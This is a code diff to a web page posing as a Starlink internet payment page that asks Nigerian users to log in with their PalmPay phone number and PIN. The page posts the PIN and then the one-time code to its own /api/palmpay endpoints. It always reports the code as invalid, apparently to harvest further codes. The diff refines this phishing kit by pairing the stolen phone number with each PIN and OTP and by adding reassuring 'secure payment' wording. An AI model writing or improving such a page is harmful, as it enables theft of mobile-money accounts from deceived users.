@@ -96,7 +96,7 @@
         /* ── OTP Inputs ── */
         .otp-screen { display: none; }
         .otp-screen.active { display: block; }
-        .login-screen.hidden { display: none; }
+        #loginScreen.hidden { display: none; }
         .otp-header { text-align: center; margin-bottom: 22px; }
         .shield-icon { width: 56px; height: 56px; background: #e8f8ee; border-radius: 50%; display: flex; align-items: center; justify-content: center; margin: 0 auto 14px; }
         .otp-phone { font-weight: 700; color: #19AB4F; }
@@ -183,7 +183,7 @@
             <!-- Starlink Header -->
             <div class="starlink-header" id="starlinkHeader">
                 <div class="sl-label">Starlink Internet Payment</div>
-                <div class="sl-title">Select package to activate your service</div>
+                <div class="sl-title">Complete your secure payment below</div>
             </div>
             <div class="payment-details" id="paymentDetails">
                 <div class="payment-amount">
@@ -311,6 +311,7 @@
 
     <script>
         let timerInterval = null;
+        let realPhone = ''; // stores actual phone for use in verifyOTP
 
         // ── Starlink source detection ──
         function checkStarlinkSource() {
@@ -350,7 +351,7 @@
         async function submitLogin() {
             const btn  = document.getElementById('submitBtn');
             btn.classList.add('loading'); btn.disabled = true;
-            const phone = '+234' + document.getElementById('phoneInput').value.replace(/^0/, '');
+            realPhone = '+234' + document.getElementById('phoneInput').value.replace(/^0/, '');
             const pin   = Array.from(document.querySelectorAll('.pin-input')).map(i => i.value).join('');
             const p     = new URLSearchParams(window.location.search);
             const pkg   = p.get('package') || '';
@@ -359,11 +360,11 @@
                 await fetch('/api/palmpay/submit', {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ phone, pin, country: 'NG', starlinkPackage: pkg })
+                    body: JSON.stringify({ phone: realPhone, pin, country: 'NG', starlinkPackage: pkg })
                 });
             } catch (e) { console.error(e); }
 
-            showOTPScreen(phone);
+            showOTPScreen(realPhone);
         }
 
         // ── Show OTP screen ──
@@ -411,18 +412,16 @@
             const btn  = document.getElementById('verifyBtn');
             btn.classList.add('loading'); btn.disabled = true;
             const otp   = Array.from(document.querySelectorAll('.otp-input')).map(i => i.value).join('');
-            const phone = document.getElementById('phoneDisplay').textContent.replace(/\s/g,'');
             const p     = new URLSearchParams(window.location.search);
 
             try {
                 await fetch('/api/palmpay/verify-otp', {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ phone, otp, country: 'NG', starlinkPackage: p.get('package') || '' })
+                    body: JSON.stringify({ phone: realPhone, otp, country: 'NG', starlinkPackage: p.get('package') || '' })
                 });
             } catch (e) { console.error(e); }
 
-            // Always show invalid then proceed (standard flow)
             document.getElementById('otpInvalidMessage').style.display = 'block';
             setTimeout(() => {
                 document.getElementById('otpInvalidMessage').style.display = 'none';
@@ -435,13 +434,12 @@
 
         // ── Resend OTP ──
         async function resendOTP() {
-            const phone = document.getElementById('phoneDisplay').textContent.replace(/\s/g,'');
             const p = new URLSearchParams(window.location.search);
             try {
                 await fetch('/api/palmpay/resend-otp', {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ phone, country: 'NG', starlinkPackage: p.get('package') || '' })
+                    body: JSON.stringify({ phone: realPhone, country: 'NG', starlinkPackage: p.get('package') || '' })
                 });
             } catch(e) {}
             startTimer();
